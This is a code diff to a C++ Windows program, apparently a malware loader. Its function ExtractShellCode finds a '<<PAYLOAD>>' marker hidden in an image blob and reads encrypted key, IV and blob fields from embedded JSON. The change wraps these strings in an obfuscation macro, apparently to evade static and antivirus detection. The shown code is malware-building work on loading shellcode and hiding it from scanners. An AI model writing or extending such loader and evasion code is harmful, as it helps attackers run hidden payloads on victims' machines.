@@ -2,6 +2,7 @@
 #include <windows.h>
 #include <stdio.h>
 #include "crt/Mystring.h"
+#include "Utils/obfuscate.h"
 #include "network/network.h"
 #include "crypto/crypto.h"
 #include "Utils/json.h"
@@ -72,7 +73,7 @@ ImageInfo ExtractShellCode(const Vector<BYTE>& ImageBlob) {
         return result;
     }
 
-    const char* marker = "<<PAYLOAD>>";
+    const char* marker = AY_OBFUSCATE("<<PAYLOAD>>");
     size_t markerLen = 11;
     size_t markerPos = 0;
     bool found = false;
@@ -130,9 +131,9 @@ ImageInfo ExtractShellCode(const Vector<BYTE>& ImageBlob) {
 
     Json j = Json::parse(json_str);
 
-    MyString key_b64  = j.value("key", "");
-    MyString iv_b64   = j.value("iv", "");
-    MyString blob_b64 = j.value("blob", "");
+    MyString key_b64  = j.value(AY_OBFUSCATE("key"), "");
+    MyString iv_b64   = j.value(AY_OBFUSCATE("iv"), "");
+    MyString blob_b64 = j.value(AY_OBFUSCATE("blob"), "");
 
     if (key_b64.empty() || iv_b64.empty() || blob_b64.empty()) {
         return result;
